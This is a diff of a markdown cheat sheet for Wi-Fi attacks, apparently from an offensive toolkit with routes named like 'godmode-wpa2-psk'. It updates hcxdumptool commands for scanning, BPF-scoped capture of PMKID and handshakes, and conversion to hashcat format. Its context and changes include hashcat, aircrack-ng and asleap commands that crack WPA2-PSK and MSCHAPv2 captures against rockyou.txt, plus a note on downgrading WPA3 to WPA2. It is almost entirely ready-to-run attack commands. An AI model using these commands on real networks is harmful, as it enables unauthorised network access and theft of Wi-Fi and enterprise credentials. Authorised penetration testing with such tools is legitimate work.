@@ -77,25 +77,19 @@ Reading `ENC/CIPHER/AUTH` → route: `WPA2 CCMP PSK` → `godmode-wpa2-psk`; `WP
 ## 4. hcxdumptool / hcxtools (modern capture + conversion)
 
 ```bash
-# NOTE: hcxdumptool >= 6.3 sets the channel/band itself; do NOT pre-set with airmon.
-#   Flags changed across versions: --enable_status -> --rds, --disable_client_attacks -> --attemptclientmax.
-#   Always confirm with: hcxdumptool --help
+# hcxdumptool 6.3+ (current 7.x) takes the plain interface and sets monitor mode, channel and MAC
+# itself: do NOT run airmon-ng first; stop NetworkManager/wpa_supplicant on that card.
+# Removed in 6.3.0: --do_rcascan, --enable_status, --filterlist_ap/--filtermode, --gpsd/--nmea, -o.
+# Channels carry a band letter (6a = 2.4 GHz ch 6, 36b = 5 GHz ch 36). Confirm with `hcxdumptool -h`.
 
-# channel assignment scan (what's on which channel) before targeting
-sudo hcxdumptool -i wlan0mon --do_rcascan
+# radio channel assessment scan (what's in range) before targeting
+sudo hcxdumptool -i wlan0 --rcascan=active --rds=1 -F
 
-# capture PMKID + handshakes to pcapng, split-screen status
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --rds=1
+# RESTRICT to in-scope BSSIDs: compile a BPF (lowercase hex, no colons), then load it
+hcxdumptool --bpfc="wlan addr1 112233445566 or wlan addr2 112233445566 or wlan addr3 112233445566 or type mgt subtype probereq" > scope.bpf
 
-# RESTRICT to in-scope BSSIDs (scope discipline) — filter list + filtermode
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --filterlist_ap=scope.txt --filtermode=2
-# scope.txt = one BSSID per line (up to 256). filtermode=2 = attack ONLY listed APs.
-
-# BPF filter alternative
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --bpfc=filter.bpf
-
-# GPS wardriving
-sudo hcxdumptool -i wlan0mon -w dump.pcapng --gpsd --nmea=track.nmea
+# capture PMKID + handshakes to pcapng with the real-time display
+sudo hcxdumptool -i wlan0 -c 6a --rds=1 --bpf=scope.bpf -w dump.pcapng
 
 # convert to hashcat 22000 (PMKID line type 01 + EAPOL type 02)
 hcxpcapngtool -o hash.hc22000 dump.pcapng
@@ -147,13 +141,13 @@ aircrack-ng -K wep-01.cap            # KoreK; default is PTW (fewer IVs needed)
 ```bash
 # WPA/WPA2-PSK  (godmode-wpa2-psk)
 hcxpcapngtool -o hash.hc22000 capture.pcapng
-hashcat -m 22000 hash.hc22000 rockyou.txt -r rules/best64.rule
+hashcat -m 22000 hash.hc22000 rockyou.txt -r rules/best66.rule
 aircrack-ng -w rockyou.txt -b <BSSID> capture-01.cap          # CPU fallback
 
 # WPA3-SAE      (godmode-wpa3-sae) — NOT offline-crackable; downgrade to WPA2 handshake first
 
 # WPA-Enterprise MSCHAPv2  (godmode-wpa-enterprise)
-hashcat -m 5500 mschap.hash rockyou.txt -r rules/best64.rule  # NetNTLMv1/MSCHAPv2
+hashcat -m 5500 mschap.hash rockyou.txt -r rules/best66.rule  # NetNTLMv1/MSCHAPv2
 asleap -C <challenge> -R <response> -W rockyou.txt
 
 # WPS PIN -> PSK (godmode-wps)
